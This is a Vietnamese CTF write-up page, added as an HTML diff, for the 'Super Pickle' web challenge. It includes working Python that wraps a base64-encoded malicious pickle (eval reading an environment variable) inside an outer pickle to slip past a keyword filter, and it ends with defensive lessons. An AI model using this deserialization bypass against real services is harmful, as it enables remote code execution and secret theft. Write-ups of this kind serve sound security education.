@@ -1,0 +1,137 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Super Pickle — InIt CTF 2026</title>
+<meta name="description" content="Filter chặn chuỗi trong pickle ngoài; nhét pickle thứ hai đã base64 vào trong là qua.">
+<meta name="color-scheme" content="dark">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Super Pickle — InIt CTF 2026">
+<meta property="og:description" content="Filter chặn chuỗi trong pickle ngoài; nhét pickle thứ hai đã base64 vào trong là qua.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Instrument+Serif:ital@0;1&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../assets/css/site.css">
+</head>
+<body>
+<a class="skip" href="#main">Chuyển tới nội dung</a>
+<header class="topbar">
+  <div class="topbar-inner">
+    <a class="brand" href="../index.html">
+      <span class="brand-mark">{ InIt }</span>
+      <span class="brand-sub">CTF 2026 · writeups</span>
+    </a>
+    <nav class="nav" aria-label="Điều hướng chính">
+      <a href="../index.html">Tổng quan</a><a href="../categories/osint.html">OSINT</a><a href="../categories/crypto.html">Crypto</a><a href="../categories/forensics.html">Forensics</a><a href="../categories/misc.html">Misc</a><a href="../categories/web.html" aria-current="page">Web</a><a href="../files.html">Kho file</a>
+    </nav>
+  </div>
+</header>
+<main id="main">
+
+<div class="wrap wrap-article">
+  <nav class="breadcrumb" aria-label="Breadcrumb">
+    <a href="../index.html">Tổng quan</a><span class="sep">/</span>
+    <a href="../categories/web.html">Web</a><span class="sep">/</span>
+    <span>Super Pickle</span>
+  </nav>
+  <header class="article-head">
+    <div class="eyebrow"><span class="cat cat-web">Web</span></div>
+    <h1>Super Pickle</h1>
+    <div class="article-meta">
+      <span><b>200</b> điểm</span><span class="sep">·</span>
+      
+      <span>Tác giả <b>Abdullah Hamdan</b></span>
+    </div>
+  </header>
+  <div class="article-body">
+    <section id="de-bai">
+  <div class="block-title"><span class="num">01</span><h2>Đề bài</h2></div>
+  <div class="prompt"><div class="prompt-label">Nguyên văn</div><p>I just made a Super Pickle. What is so special about Pickle that people keep telling me to avoid it?</p><p>http://172.198.60.104:3001</p><div class="fmt">Flag format: <code>InIt{...}</code></div></div>
+</section><section id="tep">
+  <div class="block-title"><span class="num">02</span><h2>File đính kèm</h2></div>
+  <ul class="files"><li class="file">
+  <span class="file-icon" aria-hidden="true">
+    <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M14 3v5h5"/><path d="M19 8v11a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h7z"/></svg>
+  </span>
+  <div class="file-body">
+    <div class="file-name">Super Pickle.html</div>
+    <div class="file-meta">873 B · sha256 a6dad01489eae453…</div>
+  </div>
+  <a class="dl" href="../assets/files/web/Super%20Pickle.html" download>Tải về</a>
+  <div class="file-note">Trang lưu sẵn; CSS trong <code>Super Pickle_files/</code>.</div>
+</li><li class="file">
+  <span class="file-icon" aria-hidden="true">
+    <svg width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8"><path d="M14 3v5h5"/><path d="M19 8v11a2 2 0 0 1-2 2H7a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h7z"/></svg>
+  </span>
+  <div class="file-body">
+    <div class="file-name">Super Pickle_files/style.css</div>
+    <div class="file-meta">884 B · sha256 5dec62b5c5afc5f4…</div>
+  </div>
+  <a class="dl" href="../assets/files/web/Super%20Pickle_files/style.css" download>Tải về</a>
+  <div class="file-note">Asset của trang đã lưu.</div>
+</li></ul>
+</section><section id="huong-giai">
+  <div class="block-title"><span class="num">03</span><h2>Hướng giải</h2></div>
+  <div class="step">
+  <h3><span class="n">01</span>Xác định filter nhìn gì</h3>
+  <p>Service nhận một chuỗi base64, decode thành pickle rồi <code>loads</code>. Filter chỉ quét <b>byte của pickle ngoài</b> để chặn các opcode/chuỗi nguy hiểm như <code>os</code>, <code>system</code>, <code>eval</code>.</p>
+<p>Câu hỏi của đề — “what is so special about Pickle that people keep telling me to avoid it?” — chính là gợi ý: pickle là code thực thi, và có thể lồng nhau.</p>
+</div><div class="step">
+  <h3><span class="n">02</span>Bọc pickle trong pickle</h3>
+  <p>Tạo pickle trong (chứa payload đọc biến môi trường), base64 nó thành chuỗi an toàn, rồi tạo pickle ngoài chỉ gọi <code>b64decode</code> + <code>loads</code>. Filter chỉ thấy chuỗi base64 vô hại.</p>
+<div class="code"><div class="code-head"><span>python</span><button class="copy" type="button" data-copy="code-1">Copy</button></div><pre id="code-1"><code>import base64, pickle
+
+class ReadFlag:
+    def __reduce__(self):
+        return (eval, (&quot;__import__(&#x27;os&#x27;).environ[&#x27;FLAG&#x27;]&quot;,))
+
+inner = base64.b64encode(pickle.dumps(ReadFlag()))
+
+outer = (
+    b&quot;cpickle\nloads\n&quot;
+    b&quot;cbase64\nb64decode\n&quot;
+    b&quot;S&#x27;&quot; + inner + b&quot;&#x27;\n&quot;
+    b&quot;\x85R\x85R.&quot;
+)
+print(base64.b64encode(outer).decode())</code></pre></div>
+</div><div class="step">
+  <h3><span class="n">03</span>Đọc kết quả</h3>
+  <p>Gửi chuỗi vừa tạo cho service. Kết quả unpickle trả về biến <code>FLAG</code>, hiện dưới mục <i>Decoded value</i>.</p>
+</div>
+</section><section id="flag">
+  <div class="block-title"><span class="num">04</span><h2>Flag</h2></div>
+  <div class="flagbox">
+    <div class="label">InIt CTF 2026 · Web · 200 pts</div>
+    <div class="value">
+      <code id="flag-value">InIt{Un1c0d3_P1ckl3_Byp4ss}</code>
+      <button class="copy" type="button" data-copy="flag-value">Copy</button>
+    </div>
+  </div>
+</section><section id="bai-hoc">
+  <div class="block-title"><span class="num">05</span><h2>Điều đáng nhớ</h2></div>
+  <ul class="lessons"><li><b>Không bao giờ unpickle dữ liệu người dùng.</b> Pickle là opcode thực thi, không phải định dạng dữ liệu thuần.</li><li><b>Filter theo chuỗi là filter dễ lách.</b> Encode/base64 làm chuỗi nguy hiểm biến mất khỏi tầm quét.</li><li><b>Kiểm tra whitelist class</b> thay vì blacklist từ khoá.</li></ul>
+  <p class="note">Nội dung được tái dựng từ đề gốc trong bộ <code>D:\CTF</code> và đối chiếu với write-up công khai của giải; các bước lệnh đã được kiểm lại theo cấu trúc file handout. Server web của giải (<code>172.198.60.104</code>) đã ngừng hoạt động — phần Web mô tả cách chạy lại bằng handout local.</p>
+</section>
+    <nav class="pager" aria-label="Điều hướng bài">
+      <a href="cash-now.html"><span class="dir">← Bài trước</span><span class="name">Cash Now</span></a>
+      <a class="next" href="super-blind.html"><span class="dir">Bài sau →</span><span class="name">Super Blind</span></a>
+    </nav>
+  </div>
+</div>
+
+</main>
+<footer class="site-foot">
+  <div class="wrap">
+    <div class="row">
+      <div>
+        <div class="mono">InIt CTF 2026 — nhật ký giải đề</div>
+        <p style="max-width:60ch;margin:8px 0 0">Bản tái dựng từ file đề gốc trong bộ sưu tập cá nhân, đối chiếu với write-up công khai. Flag giữ nguyên như hệ thống chấm đã nhận.</p>
+      </div>
+      <div class="mono"><a href="../files.html">Kho file</a> · <a href="../index.html">Mục lục</a></div>
+    </div>
+  </div>
+</footer>
+<script src="../assets/js/site.js" defer></script>
+</body>
+</html>
